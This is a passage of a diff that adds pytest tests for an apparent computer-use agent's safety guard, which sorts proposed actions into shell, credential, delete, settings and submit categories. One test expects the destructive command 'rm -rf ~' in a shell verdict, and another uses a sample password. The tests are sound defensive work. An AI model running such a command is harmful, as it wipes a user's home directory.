+    assert verdict.category is GuardCategory.SHELL
+    assert "rm -rf ~\\n" in verdict.what
+
+
+def test_credential_card_never_shows_the_typed_text() -> None:
+    state = _login_form()
+    verdict = _verdict("type_text", {"element_id": 4, "text": "hunter2\n", "mode": "insert"}, state)
+    assert verdict.category is GuardCategory.CREDENTIAL
+    assert "hunter2" not in verdict.what + verdict.full_what + verdict.why + verdict.target_key
+
+
+# Minor items
+
+
+def test_drag_to_delete_outlines_the_drop_target() -> None:
+    state = screen(
+        _window(), el(10, "AXRow", "a.txt", (300.0, 100.0, 200.0, 20.0)),
+        el(11, "AXButton", "Trash", (10.0, 700.0, 40.0, 40.0)),
+    )
+    verdict = _verdict("drag", {"element_id": 10, "to_element_id": 11}, state)
+    assert verdict.category is GuardCategory.DELETE
+    assert verdict.frame == (10.0, 700.0, 40.0, 40.0)
+    point = _verdict(
+        "drag", {"element_id": 10, "to_x": 1300.0, "to_y": 850.0, "why_coordinates": "dock"},
+        screen(el(10, "AXRow", "a.txt", (300.0, 100.0, 200.0, 20.0))),
+    )
+    assert point.frame == (1300.0, 850.0, 0.0, 0.0)
+
+
+@pytest.mark.parametrize(
+    "name",
+    ["System Settings.app", "System Preferences.app", "com.apple.systempreferences",
+     "com.apple.Settings"],
+)
+def test_open_system_settings_variants_is_settings(name: str) -> None:
+    assert _cat("open_app", {"name": name}, screen(_window())) is GuardCategory.SETTINGS
+
+
+@pytest.mark.parametrize("combo", ["ctrl+m", "ctrl+j", "ctrl+o"])
+def test_control_return_equivalents_in_a_web_search_field_are_submit(combo: str) -> None:
+    state = screen(
+        _window(), el(3, "AXTextField", "Search", focused=True),
+        bundle="com.google.Chrome", url="https://www.google.com/",
+    )
+    assert _cat("key", {"combo": combo}, state) is GuardCategory.SEND_SUBMIT
+
+
+@pytest.mark.parametrize("combo", ["numpad_enter", "keypadenter", "ret", "linefeed"])
+def test_probe_key_spellings_are_refused_before_the_guard(combo: str) -> None:
+    from agent_host.computer_use.actions import InvalidAction
+
+    with pytest.raises(InvalidAction):
+        plan("key", {"combo": combo}, screen(_window()))
+
+
+def test_clear_button_in_a_calm_dialog_is_still_delete() -> None:
+    # No destructive wording in the dialog, but the button itself clears data.
+    state = _dialog("Search history", "Clear")
+    assert _cat("click", {"element_id": 4}, state) is GuardCategory.DELETE
